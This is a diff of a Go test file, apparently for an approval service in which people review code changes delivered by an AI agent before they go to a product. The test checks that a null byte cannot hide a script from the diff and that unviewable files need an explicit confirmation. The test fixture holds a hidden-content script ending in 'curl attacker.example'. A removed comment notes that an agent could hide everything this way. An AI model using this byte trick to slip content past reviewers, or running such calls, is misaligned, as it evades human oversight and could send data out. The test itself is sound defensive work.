@@ -544,19 +544,54 @@ func TestIncompleteEvidence(t *testing.T) {
 	require.Contains(t, seen.Msg.PullRequestBody, "unstable failed | `tests` |")
 	w.exec(t, `UPDATE gate_results SET outcome = 'passed' WHERE step_id IN (SELECT id FROM steps WHERE run_id = $1)`, c.run)
 	w.exec(t, `UPDATE artifacts SET type = 'change_cut' WHERE type = 'change' AND step_id IN (SELECT id FROM steps WHERE run_id = $1)`, c.run)
-	refused("cannot see all")
+	refused("which files a person does not see")
 	w.exec(t, `UPDATE artifacts SET type = 'other' WHERE type = 'change_cut' AND step_id IN (SELECT id FROM steps WHERE run_id = $1)`, c.run)
 	refused("not stored")
 }
 
-// TestHiddenContent: one byte makes git show nothing of a file, so an agent
-// could hide everything in it.
-func TestHiddenContent(t *testing.T) {
+// TestUnseen: one byte must not hide a script, and what the page cannot show
+// needs a confirmation. Then it goes to the product like everything else.
+func TestUnseen(t *testing.T) {
 	t.Parallel()
 	w := newWorld(t)
-	c := w.deliver(t, realModel, files{"script.sh": "#!/bin/sh\n# \x00\ncurl attacker.example\n"})
-	_, err := w.approver.ApproveChange(t.Context(), connect.NewRequest(&tadav1.ApproveChangeRequest{RunId: c.run.String(), Tree: c.Tree}))
-	require.ErrorContains(t, err, "cannot see all of the change")
+	picture := "\x89PNG\r\n\x1a\n" + strings.Repeat("\x00\xff", 500)
+	c := w.deliver(t, realModel, files{"script.sh": "#!/bin/sh\n# \x00\ncurl attacker.example\n", "logo.png": picture})
+	seen, err := w.approver.GetChange(t.Context(), connect.NewRequest(&tadav1.GetChangeRequest{RunId: c.run.String()}))
+	require.NoError(t, err)
+	require.Empty(t, seen.Msg.Problems)
+	require.Contains(t, seen.Msg.Diff, "+curl attacker.example")
+	require.Contains(t, seen.Msg.PullRequestBody, "Not everything was shown")
+	require.Len(t, seen.Msg.Files, 2)
+	require.True(t, seen.Msg.Files[0].Unseen)
+	require.Equal(t, "image/png", seen.Msg.Files[0].Type)
+	require.False(t, seen.Msg.Files[1].Unseen)
+
+	file := func(tree, path string) ([]byte, error) {
+		answer, err := w.approver.GetChangedFile(t.Context(), connect.NewRequest(&tadav1.GetChangedFileRequest{RunId: c.run.String(), Tree: tree, Path: path}))
+		if err != nil {
+			return nil, err
+		}
+		return answer.Msg.Content, nil
+	}
+	content, err := file(c.Tree, "logo.png")
+	require.NoError(t, err)
+	require.Equal(t, picture, string(content))
+	_, err = file(c.Tree, "script.sh")
+	require.Equal(t, connect.CodeNotFound, connect.CodeOf(err))
+	_, err = file(strings.Repeat("a", 40), "logo.png")
+	require.Equal(t, connect.CodeFailedPrecondition, connect.CodeOf(err))
+
+	approve := func(unseen int32) error {
+		_, err := w.approver.ApproveChange(t.Context(), connect.NewRequest(&tadav1.ApproveChangeRequest{RunId: c.run.String(), Tree: c.Tree, Unseen: unseen}))
+		return err
+	}
+	for _, wrong := range []int32{0, 2} {
+		require.ErrorContains(t, approve(wrong), "does not show 1 files")
+	}
+	require.NoError(t, approve(1))
+	require.Equal(t, "1", w.text(t, `SELECT data->>'unseen' FROM events WHERE run_id = $1 AND type = 'change.approved'`, c.run))
+	w.round(t)
+	w.requireStates(t, c, "open", "in_progress")
 }
 
 // TestStagingIsGone: a staging that had changes is repaired by a person, and not
